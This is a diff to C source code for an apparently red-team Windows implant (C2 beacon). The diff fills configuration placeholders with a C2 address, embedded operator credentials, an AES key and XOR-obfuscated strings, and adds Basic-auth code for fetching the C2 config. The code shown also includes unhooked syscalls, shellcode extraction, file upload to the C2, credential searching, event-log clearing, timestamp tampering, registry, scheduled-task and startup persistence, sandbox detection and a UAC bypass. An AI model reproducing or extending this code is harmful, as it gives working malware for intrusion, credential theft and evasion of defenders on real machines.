@@ -232,29 +232,29 @@ WCHAR* UTF8ToWide(const char* utf8) {
 // =================================================================================================
 
 // === STRING OBFUSCATION ===
-unsigned char OBF_TARGET_PROCESS[] = { $OBF_PROC_BYTES, 0 };
-unsigned char OBF_USER_AGENT[] = { $OBF_UA_BYTES, 0 };
+unsigned char OBF_TARGET_PROCESS[] = { 112,9,28,100,90,93,87,92,68,64,28,96,74,64,71,86,94,0,1,28,64,69,80,91,92,64,71,29,86,75,86, 0 };
+unsigned char OBF_USER_AGENT[] = { 126,92,73,90,95,95,82,28,6,29,3,19,27,100,90,93,87,92,68,64,19,125,103,19,2,3,29,3,8,19,100,90,93,5,7,8,19,75,5,7,26,19,114,67,67,95,86,100,86,81,120,90,71,28,6,0,4,29,0,5,19,27,120,123,103,126,127,31,19,95,90,88,86,19,116,86,80,88,92,26,19,112,91,65,92,94,86,28,2,1,3,29,3,29,3,29,3,19,96,82,85,82,65,90,28,6,0,4,29,0,5, 0 };
 
 // === CONFIGURATION ===
-#define XOR_KEY $XOR_KEY_HEX
+#define XOR_KEY 0x33
 #define DEBUG
-#define TIMEOUT $TIMEOUT
-#define MAX_RESPONSE_SIZE $MAX_SIZE
-#define C2_URL "$URL"
-#define MALEABLE "$MALEABLE"
-#define CLIENT_ID "$CLIENT_ID"
-#define SLEEP_BASE $SLEEP_BASE  // ms
-#define MIN_JITTER $MIN_JITTER    // $MIN_JITTER%
-#define MAX_JITTER $MAX_JITTER    // $MAX_JITTER%
+#define TIMEOUT 15
+#define MAX_RESPONSE_SIZE 2097152
+#define C2_URL "https://192.168.122.1:4444"
+#define MALEABLE "/gmail/v1/users/"
+#define CLIENT_ID "windows"
+#define SLEEP_BASE 6000  // ms
+#define MIN_JITTER 30    // 30%
+#define MAX_JITTER 60    // 60%
 #define MAX_RETRIES 3
-#define C2_HOST "$C2_HOST"
-#define LC2_HOST L"$C2_HOST"
-#define C2_USER "$C2_USER"
-#define C2_PASS "$C2_PASS"
-#define C2_PORT $C2_PORT
+#define C2_HOST "192.168.122.1"
+#define LC2_HOST L"192.168.122.1"
+#define C2_USER "operator_a3hpxr0p"
+#define C2_PASS "2&tkYTSGGlbzj-31di^k"
+#define C2_PORT 4444
 #define CONFIG_PATH L"/config.json"
-#define C2_PATH "$MALEABLE$CLIENT_ID"
-#define LC2_PATH L"$MALEABLE$CLIENT_ID"
+#define C2_PATH "/gmail/v1/users/windows"
+#define LC2_PATH L"/gmail/v1/users/windows"
 #ifndef min
 #define min(a,b) (((a) < (b)) ? (a) : (b))
 #endif
@@ -264,8 +264,8 @@ unsigned char OBF_USER_AGENT[] = { $OBF_UA_BYTES, 0 };
 #ifndef INVALID_SOCKET
 #define INVALID_SOCKET (SOCKET)(~0)
 #endif
-#define USER_AGENT  L"$USER_AGENT"
-#define USER_AGENT_A "$USER_AGENT"
+#define USER_AGENT  L"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+#define USER_AGENT_A "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
 #define IMAGE_DOS_SIGNATURE 0x5A4D
 #define IMAGE_NT_SIGNATURE 0x00004550
 #define IMAGE_NT_OPTIONAL_HDR32_MAGIC 0x10b
@@ -291,13 +291,7 @@ unsigned char OBF_USER_AGENT[] = { $OBF_UA_BYTES, 0 };
 #define ProcessBasicInformation 0
 #endif
 
-#define CHECK_ERROR(cond, msg) \
-    do { \
-        if (!(cond)) { \
-            printf("[-] %s: %lu\n", msg, GetLastError()); \
-            return FALSE; \
-        } \
-    } while(0)
+#define CHECK_ERROR(cond, msg)     do {         if (!(cond)) {             printf("[-] %s: %lu\n", msg, GetLastError());             return FALSE;         }     } while(0)
 
 
 typedef struct _PROCESS_BASIC_INFORMATION {
@@ -390,7 +384,7 @@ typedef NTSTATUS (NTAPI *PSECPKG_KERNEL_FUNCTION)(
 
 
 // Clave AES-256 en bytes
-const char* aes_key_hex = "$AES_KEY";
+const char* aes_key_hex = "e284e1b8ae3b71d5dde0dcb28d7b83d199c0f3dd0058dba2a43c60bb25a157a7";
 
 BYTE aes_key[32];
 
@@ -504,7 +498,7 @@ BOOL InitializeUnhookedSyscalls()
     }
 
     // Abrir y leer ntdll.dll desde disco
-    HANDLE hFile = CreateFileA("C:\\\\Windows\\\\System32\\\\ntdll.dll", GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+    HANDLE hFile = CreateFileA("C:\\Windows\\System32\\ntdll.dll", GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
     if (hFile == INVALID_HANDLE_VALUE) {
         VirtualFree(stubCreateFile, 0, MEM_RELEASE);
         VirtualFree(stubWriteMem, 0, MEM_RELEASE);
@@ -755,10 +749,10 @@ BOOL WriteProcessMemory_Unhooked(
 }
 // User-Agents
 const char* USER_AGENTS[] = {
-    "$USER_AGENT",
-    "$USER_AGENT1",
-    "$USER_AGENT2",
-    "$USER_AGENT3"
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
 };
 #define NUM_USER_AGENTS 4
 
@@ -772,9 +766,9 @@ const char* TRAFFIC_URLS[] = {
 #define NUM_URLS 4
 
 const char* TRAFFIC_UAS[] = {
-    "$USER_AGENT",
-    "$USER_AGENT1",
-    "$USER_AGENT2"
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
 };
 #define NUM_UAS 3
 
@@ -1034,7 +1028,7 @@ __declspec(dllexport) void BeaconPrintf(int type, const char * fmt, ...) {
     //int usable = (len > max_json_content) ? max_json_content : len;
     
     // A function to escape JSON would be ideal here
-    //snprintf(json, sizeof(json), "{\\"output\\":\\"%.*s\\"}", usable, buffer);
+    //snprintf(json, sizeof(json), "{\"output\":\"%.*s\"}", usable, buffer);
     
     //char *encrypted = encrypt_data(json);
     //if (encrypted) {
@@ -1061,7 +1055,7 @@ __declspec(dllexport) void BeaconOutput(int type, const char * data, int len) {
     char json[8192];
     int max = sizeof(json) - 50;
     int usable = (strlen(copy) > max) ? max : strlen(copy);
-    snprintf(json, sizeof(json), "{\\"output\\":\\"%.*s\\"}", usable, copy);
+    snprintf(json, sizeof(json), "{\"output\":\"%.*s\"}", usable, copy);
     retry_http_request(C2_URL, "POST", json, 1);
     free(copy);
 }
@@ -1358,7 +1352,7 @@ BOOL anti_analysis() {
     }
 
     HKEY hKey;
-    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\\\DESCRIPTION\\\\System", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
         char buffer[256];
         DWORD size = sizeof(buffer);
         if (RegQueryValueExA(hKey, "SystemBiosVersion", NULL, NULL, (LPBYTE)buffer, &size) == ERROR_SUCCESS) {
@@ -1375,7 +1369,7 @@ BOOL anti_analysis() {
 }
 
 BOOL load_lazyconf() {
-    const char* url = "$URL/config.json";
+    const char* url = "https://192.168.122.1:4444/config.json";
     const char* method = "GET";
     const char* data = NULL;
     int max_retries = 3;
@@ -1489,7 +1483,41 @@ BOOL load_lazyconf() {
             }
         }
 
-        // No hay headers ni datos
+        // Basic auth over the embedded C2 credentials
+        char auth_header[512];
+        char auth_plain[256];
+        int auth_len = snprintf(auth_plain, sizeof(auth_plain), "%s:%s", C2_USER, C2_PASS);
+        if (auth_len < 0 || auth_len >= (int)sizeof(auth_plain)) {
+            WinHttpCloseHandle(hRequest);
+            WinHttpCloseHandle(hConnect);
+            WinHttpCloseHandle(hSession);
+            Sleep(1000);
+            continue;
+        }
+        char* auth_b64 = base64_encode((const unsigned char*)auth_plain, (size_t)auth_len);
+        if (!auth_b64) {
+            WinHttpCloseHandle(hRequest);
+            WinHttpCloseHandle(hConnect);
+            WinHttpCloseHandle(hSession);
+            Sleep(1000);
+            continue;
+        }
+        int hdr_len = snprintf(auth_header, sizeof(auth_header),
+            "Authorization: Basic %s\r\n", auth_b64);
+        if (hdr_len < 0 || hdr_len >= (int)sizeof(auth_header)) {
+            free(auth_b64);
+            WinHttpCloseHandle(hRequest);
+            WinHttpCloseHandle(hConnect);
+            WinHttpCloseHandle(hSession);
+            Sleep(1000);
+            continue;
+        }
+        free(auth_b64);
+        if (!WinHttpAddRequestHeaders(hRequest, UTF8ToWide(auth_header), (DWORD)-1,
+            WINHTTP_ADDREQ_FLAG_ADD)) {
+            printf("[-] load_lazyconf: headers error\n");
+            fflush(stdout);
+        }
         BOOL sent = WinHttpSendRequest(
             hRequest,
             WINHTTP_NO_ADDITIONAL_HEADERS, 0,
@@ -1738,8 +1766,8 @@ int extract_shellcode(const char* input, size_t len, unsigned char** out) {
     size_t count = 0;
 
     for (size_t i = 0; i < len - 3; i++) {
-        if (input[i] == '\\\\' && input[i+1] == 'x' && i+3 < len) {
-            char hex[3] = { input[i+2], input[i+3], '\\0' };
+        if (input[i] == '\\' && input[i+1] == 'x' && i+3 < len) {
+            char hex[3] = { input[i+2], input[i+3], '\0' };
             char* end;
             long val = strtol(hex, &end, 16);
             if (end == hex + 2 && val >= 0 && val <= 255) {
@@ -2525,7 +2553,7 @@ void cleanupProxy() {
 BOOL compressDirectory(const char* dirPath) {
     char cmd[1024];
     snprintf(cmd, sizeof(cmd), 
-        "powershell -command \\"Compress-Archive -Path '%s\\\\*' -DestinationPath '%s.zip' -Force\\"", 
+        "powershell -command \"Compress-Archive -Path '%s\\*' -DestinationPath '%s.zip' -Force\"", 
         dirPath, dirPath);
     
     return system(cmd) == 0;
@@ -2557,13 +2585,13 @@ BOOL UploadFileToC2(const char* url, const char* filePath) {
     fclose(fp);
 
     const char* boundary = "----WebKitFormBoundary7MA4YWxkTrZu0gW";
-    const char* filename = strrchr(filePath, '\\\\');
+    const char* filename = strrchr(filePath, '\\');
     filename = filename ? filename + 1 : filePath;
 
     // Calculate multipart body size
     DWORD bodySize = 0;
     bodySize += strlen("--") + strlen(boundary) + strlen("\r\n");
-    bodySize += strlen("Content-Disposition: form-data; name=\\"file\\"; filename=\\"") + strlen(filename) + strlen("\\"\r\n");
+    bodySize += strlen("Content-Disposition: form-data; name=\"file\"; filename=\"") + strlen(filename) + strlen("\"\r\n");
     bodySize += strlen("Content-Type: application/octet-stream\r\n\r\n");
     bodySize += fileSize;
     bodySize += strlen("\r\n--") + strlen(boundary) + strlen("--\r\n");
@@ -2576,7 +2604,7 @@ BOOL UploadFileToC2(const char* url, const char* filePath) {
 
     char* ptr = body;
     ptr += sprintf(ptr, "--%s\r\n", boundary);
-    ptr += sprintf(ptr, "Content-Disposition: form-data; name=\\"file\\"; filename=\\"%s\\"\r\n", filename);
+    ptr += sprintf(ptr, "Content-Disposition: form-data; name=\"file\"; filename=\"%s\"\r\n", filename);
     ptr += sprintf(ptr, "Content-Type: application/octet-stream\r\n\r\n");
     memcpy(ptr, fileData, fileSize);
     ptr += fileSize;
@@ -2735,26 +2763,26 @@ BOOL FileExistsA(const char* filePath) {
 
 // selfdestruct.c
 void selfDestruct() {
-    printf("[*] Initiating self-destruct...\\n");
+    printf("[*] Initiating self-destruct...\n");
     fflush(stdout);
     
     char exePath[MAX_PATH];
     if (!GetModuleFileNameA(NULL, exePath, MAX_PATH)) {
-        printf("[-] Failed to get executable path\\n");
+        printf("[-] Failed to get executable path\n");
         return;
     }
     
     // Eliminar del registro
     HKEY hKey;
     if (RegOpenKeyExA(HKEY_CURRENT_USER, 
-        "Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run", 
+        "Software\\Microsoft\\Windows\\CurrentVersion\\Run", 
         0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
         RegDeleteValueA(hKey, "SystemMaintenance");
         RegCloseKey(hKey);
     }
     
     // Eliminar tarea programada
-    system("schtasks /delete /tn \\"SystemMaintenanceTask\\" /f > nul 2>&1");
+    system("schtasks /delete /tn \"SystemMaintenanceTask\" /f > nul 2>&1");
     
     // Preparar comando PowerShell robusto, ESCAPADO PARA BASH
     char cmd[2048];
@@ -2762,12 +2790,12 @@ void selfDestruct() {
         "cmd.exe /c "
         "timeout /t 3 > nul & "
         "powershell -Command \""
-            "\$ErrorActionPreference='SilentlyContinue'; "
-            "for(\$i=0; \$i -lt 5; \$i++){ "
+            "$ErrorActionPreference='SilentlyContinue'; "
+            "for($i=0; $i -lt 5; $i++){ "
                 "Start-Sleep -Seconds 2; "
                 "try{ Remove-Item -Force -Path '%s' -ErrorAction Stop; exit } catch{} "
             "}; "
-            "Remove-ItemProperty -Path 'HKCU:\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run' -Name 'SystemMaintenance' -ErrorAction SilentlyContinue"
+            "Remove-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'SystemMaintenance' -ErrorAction SilentlyContinue"
         "\" > nul 2>&1",
         exePath);
     
@@ -2867,7 +2895,7 @@ char* searchCredentials(const char* basePath) {
         printf("[-] Path too long: %s\n", basePath);
         return NULL;
     }
-    snprintf(searchPath, sizeof(searchPath), "%s\\\\*", basePath);
+    snprintf(searchPath, sizeof(searchPath), "%s\\*", basePath);
 
     WIN32_FIND_DATAA ffd;
     HANDLE hFind = FindFirstFileA(searchPath, &ffd);
@@ -2898,7 +2926,7 @@ char* searchCredentials(const char* basePath) {
         if (strlen(basePath) + strlen(ffd.cFileName) + 2 >= MAX_PATH) {
             continue; // Path demasiado largo
         }
-        snprintf(filePath, sizeof(filePath), "%s\\\\%s", basePath, ffd.cFileName);
+        snprintf(filePath, sizeof(filePath), "%s\\%s", basePath, ffd.cFileName);
 
         if (ffd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
             // Controlled recursion (avoid infinite depth)
@@ -3025,7 +3053,7 @@ void obfuscateFileTimestamps(const char* basePath, int depth) {
     }
     
     char searchPath[MAX_PATH];
-    snprintf(searchPath, sizeof(searchPath), "%s\\\\*", basePath);
+    snprintf(searchPath, sizeof(searchPath), "%s\\*", basePath);
     
     WIN32_FIND_DATAA ffd;
     HANDLE hFind = FindFirstFileA(searchPath, &ffd);
@@ -3040,7 +3068,7 @@ void obfuscateFileTimestamps(const char* basePath, int depth) {
             continue;
         
         char filepath[MAX_PATH];
-        snprintf(filepath, sizeof(filepath), "%s\\\\%s", basePath, ffd.cFileName);
+        snprintf(filepath, sizeof(filepath), "%s\\%s", basePath, ffd.cFileName);
         
         if (ffd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
             obfuscateFileTimestamps(filepath, depth + 1);  // Incrementar profundidad
@@ -3171,7 +3199,7 @@ void restartClient() {
     si.cb = sizeof(si);
 
     char cmdLine[MAX_PATH];
-    snprintf(cmdLine, sizeof(cmdLine), "\\"%s\\"", executable);
+    snprintf(cmdLine, sizeof(cmdLine), "\"%s\"", executable);
 
     if (CreateProcessA(
         executable,
@@ -3811,8 +3839,8 @@ void cleanSystemLogs() {
     system("doskey /reinstall");
 
     // 2. Borrar archivos temporales comunes
-    system("del /f /q %TEMP%\\\beacon_temp_* 2>nul");
-    system("del /f /q %TEMP%\\\*.tmp 2>nul");
+    system("del /f /q %TEMP%\\beacon_temp_* 2>nul");
+    system("del /f /q %TEMP%\\*.tmp 2>nul");
 
     // 4. Limpiar el historial de comandos de la consola (cmd.exe)
     HANDLE hConOut = CreateFileA_Unhooked("CONOUT$", GENERIC_WRITE, FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
@@ -3835,7 +3863,7 @@ void cleanSystemLogs() {
         CloseHandle(hToken);
     }
 
-    system("powershell -nop -c \\"Clear-EventLog -LogName Application,Security,System -ErrorAction SilentlyContinue\\"");
+    system("powershell -nop -c \"Clear-EventLog -LogName Application,Security,System -ErrorAction SilentlyContinue\"");
 
     printf("[+] System cleanup attempt completed.\n");
 }
@@ -3853,7 +3881,7 @@ BOOL ensurePersistence() {
     // Method 1: Startup registry (HKCU) - Safe and common
     HKEY hKey;
     if (RegOpenKeyExA(HKEY_CURRENT_USER,
-        "Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run",
+        "Software\\Microsoft\\Windows\\CurrentVersion\\Run",
         0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
 
         if (RegSetValueExA(hKey, "SystemMaintenance", 0, REG_SZ,
@@ -3868,7 +3896,7 @@ BOOL ensurePersistence() {
     // Method 2: Scheduled task as current user (no SYSTEM)
     char cmd[1024];
     snprintf(cmd, sizeof(cmd),
-        "schtasks /create /tn \\"SystemMaintenanceTask\\" /tr \\"%s\\" /sc onlogon /rl HIGHEST /f >nul 2>&1",
+        "schtasks /create /tn \"SystemMaintenanceTask\" /tr \"%s\" /sc onlogon /rl HIGHEST /f >nul 2>&1",
         executable);
 
     int result = system(cmd);
@@ -3880,14 +3908,14 @@ BOOL ensurePersistence() {
 
     // Method 3: Hidden file in Startup with legitimate name
     char startupPath[MAX_PATH];
-    ExpandEnvironmentStringsA("%APPDATA%\\\\Microsoft\\\\Windows\\\\Start Menu\\\\Programs\\\\Startup\\\\svchost.bat",
+    ExpandEnvironmentStringsA("%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\svchost.bat",
                              startupPath, sizeof(startupPath));
 
     FILE* f = fopen(startupPath, "w");
     if (f) {
         // Uses hidden attributes and silent execution
-        fprintf(f, "@echo off\nif not exist \\"%s\\" exit\n", executable);
-        fprintf(f, "start \\"\\" /min \\"%s\\" >nul 2>&1\n", executable);
+        fprintf(f, "@echo off\nif not exist \"%s\" exit\n", executable);
+        fprintf(f, "start \"\" /min \"%s\" >nul 2>&1\n", executable);
         fclose(f);
 
         // Hacer archivo oculto
@@ -3948,8 +3976,8 @@ BOOL isSandboxEnvironment() {
     if (adapterInfo) free(adapterInfo);
 
     // 4. Dispositivos de disco virtual
-    if (GetDriveTypeA("C:\\\\") == DRIVE_FIXED) {
-        HANDLE h = CreateFileA_Unhooked("\\\\\\\\.\\\\PhysicalDrive0", 0, FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (GetDriveTypeA("C:\\") == DRIVE_FIXED) {
+        HANDLE h = CreateFileA_Unhooked("\\\\.\\PhysicalDrive0", 0, FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
         if (h != INVALID_HANDLE_VALUE) {
             STORAGE_PROPERTY_QUERY query = { StorageDeviceProperty };
             STORAGE_DEVICE_DESCRIPTOR descriptor;
@@ -3990,12 +4018,12 @@ BOOL executeUACBypass(const char* payloadPath) {
     // Claves del registro
     const char* regKey = "Environment";
     const char* regValue = "windir";
-    const char* maliciousCmd = "\\\\??\\\\C:\\\\Windows\\\\System32\\\\cmd.exe /k %windir%";
+    const char* maliciousCmd = "\\??\\C:\\Windows\\System32\\cmd.exe /k %windir%";
 
     // Escribir en HKCU\Environment\windir
     HKEY hKey;
     if (RegOpenKeyA(HKEY_CURRENT_USER, regKey, &hKey) != ERROR_SUCCESS) {
-        printf("[-] Failed to open HKCU\\\\Environment.\n");
+        printf("[-] Failed to open HKCU\\Environment.\n");
         return FALSE;
     }
 
@@ -5077,16 +5105,16 @@ void handleAtomic(char* command) {
         return;
     }
     int len = strlen(scriptPath);
-    if (len > 0 && scriptPath[len-1] != '\\\\' && scriptPath[len-1] != '/') {
-        strcat(scriptPath, "\\\\");
+    if (len > 0 && scriptPath[len-1] != '\\' && scriptPath[len-1] != '/') {
+        strcat(scriptPath, "\\");
     }
     strcat(scriptPath, scriptName);
 
     // Limpiar script va a /temp
     GetTempPathA(MAX_PATH, cleanScriptPath);
     len = strlen(cleanScriptPath);
-    if (len > 0 && cleanScriptPath[len - 1] != '\\\\' && cleanScriptPath[len - 1] != '/') {
-        strcat(cleanScriptPath, "\\\\");
+    if (len > 0 && cleanScriptPath[len - 1] != '\\' && cleanScriptPath[len - 1] != '/') {
+        strcat(cleanScriptPath, "\\");
     }
     strcat(cleanScriptPath, cleanScriptName);
 
@@ -5108,7 +5136,7 @@ void handleAtomic(char* command) {
 
     // Ejecutar: powershell -Command .\atomic_test_*.ps1
     char cmd[MAX_PATH];
-    snprintf(cmd, sizeof(cmd), "powershell -Command .\\\\%s", scriptName);
+    snprintf(cmd, sizeof(cmd), "powershell -Command .\\%s", scriptName);
 
     printf("[*] Executing test script: %s\n", cmd);
     fflush(stdout);
@@ -5130,7 +5158,7 @@ void handleAtomic(char* command) {
         obfuscateFileTimestamp(cleanScriptPath);
 
         char cleanCmd[MAX_PATH];
-        snprintf(cleanCmd, sizeof(cleanCmd), "powershell -Command .\\%s", cleanScriptName);
+        snprintf(cleanCmd, sizeof(cleanCmd), "powershell -Command .\%s", cleanScriptName);
 
         printf("[*] Executing cleanup script: %s\n", cleanCmd);
         fflush(stdout);
